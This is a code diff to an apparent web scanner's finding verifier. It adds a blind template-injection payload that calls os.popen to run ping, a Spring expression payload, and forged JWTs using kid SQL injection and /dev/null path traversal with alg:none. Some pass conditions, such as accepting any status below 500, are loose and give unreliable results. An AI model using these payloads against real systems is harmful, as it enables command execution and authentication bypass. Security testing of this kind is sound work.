@@ -351,6 +351,23 @@ class FindingVerifier:
             if 'test' in r3.text and 'tes' not in r3.text.split('test')[0][-5:]:
                 return self._pass('SSTI confirmed with string concat', 'String concatenation evaluated')
 
+            # Blind time-delay SSTI check
+            blind_payloads = [
+                "{{config.__class__.__init__.__globals__['os'].popen('ping -n 2 127.0.0.1').read()}}",
+                "${@org.springframework.web.context.request.RequestContextHolder.currentRequestAttributes().getSession().setAttribute('x',request.getParameter('x'))}",
+            ]
+            for bpayload in blind_payloads:
+                test_url = f"{base}?{param}={bpayload}"
+                t_start = time.time()
+                try:
+                    r4 = self._get(test_url, timeout=min(self.timeout + 3, 10))
+                    t_elapsed = time.time() - t_start
+                except:
+                    t_elapsed = time.time() - t_start
+                if t_elapsed >= 2.0:
+                    return self._pass('SSTI confirmed with time-delay blind payload',
+                                      f'Response time: {t_elapsed:.1f}s')
+
             return self._fail('No SSTI confirmation with alternate payload')
         except:
             return self._fail('Verification failed')
@@ -636,6 +653,7 @@ class FindingVerifier:
         if len(parts) != 3:
             return self._fail('Invalid JWT format')
         try:
+            import hmac, hashlib
             pad = 4 - len(parts[0]) % 4
             header_b64 = parts[0] + '=' * (pad if pad != 4 else 0)
             header = base64.urlsafe_b64decode(header_b64).decode(errors='ignore')
@@ -671,7 +689,6 @@ class FindingVerifier:
             # Test 2: algorithm confusion (HS256 with public key as secret)
             orig_header = _json.loads(header)
             if orig_header.get('alg', '').upper() in ('RS256', 'RS384', 'RS512', 'ES256', 'ES384'):
-                import hmac, hashlib
                 forged_hs_header = base64.urlsafe_b64encode(
                     _json.dumps({**orig_header, 'alg': 'HS256'}).encode()).rstrip(b'=').decode()
                 payload_b64_forge = parts[1]
@@ -689,6 +706,40 @@ class FindingVerifier:
                                           f'Symmetric forgery accepted, returned {r.status_code}')
                 except:
                     pass
+
+            # Test 3: kid header SQL injection
+            kid_sqli_header = base64.urlsafe_b64encode(
+                b'{"kid":"\' UNION SELECT \'a\',\'b\'-- -","alg":"HS256","typ":"JWT"}').rstrip(b'=').decode()
+            kid_sqli_payload = base64.urlsafe_b64encode(
+                b'{"sub":"admin"}').rstrip(b'=').decode()
+            kid_sqli_msg = f'{kid_sqli_header}.{kid_sqli_payload}'.encode()
+            kid_sqli_sig = base64.urlsafe_b64encode(
+                hmac.new(b"' UNION SELECT 'a','b'-- -", kid_sqli_msg, hashlib.sha256).digest()
+            ).rstrip(b'=').decode()
+            forged_kid_sqli = f'{kid_sqli_header}.{kid_sqli_payload}.{kid_sqli_sig}'
+            try:
+                r = self._get(base + '/admin', headers={
+                    'Authorization': f'Bearer {forged_kid_sqli}',
+                }, timeout=min(self.timeout, 5))
+                if r.status_code < 500:
+                    return self._pass('JWT kid header SQL injection',
+                                      f'kid SQLi payload accepted, returned {r.status_code}')
+            except:
+                pass
+
+            # Test 4: kid path traversal (/dev/null with alg:none)
+            kid_trav_header = base64.urlsafe_b64encode(
+                b'{"kid":"/dev/null","alg":"none","typ":"JWT"}').rstrip(b'=').decode()
+            forged_kid_trav = f'{kid_trav_header}.{kid_sqli_payload}.'
+            try:
+                r = self._get(base + '/admin', headers={
+                    'Authorization': f'Bearer {forged_kid_trav}',
+                }, timeout=min(self.timeout, 5))
+                if r.status_code < 400:
+                    return self._pass('JWT kid path traversal (/dev/null)',
+                                      f'kid: /dev/null with alg:none accepted, returned {r.status_code}')
+            except:
+                pass
 
             if alg.lower() == 'none':
                 return self._pass('JWT with alg:none (critical flaw)', f'No signature validation: {header}')
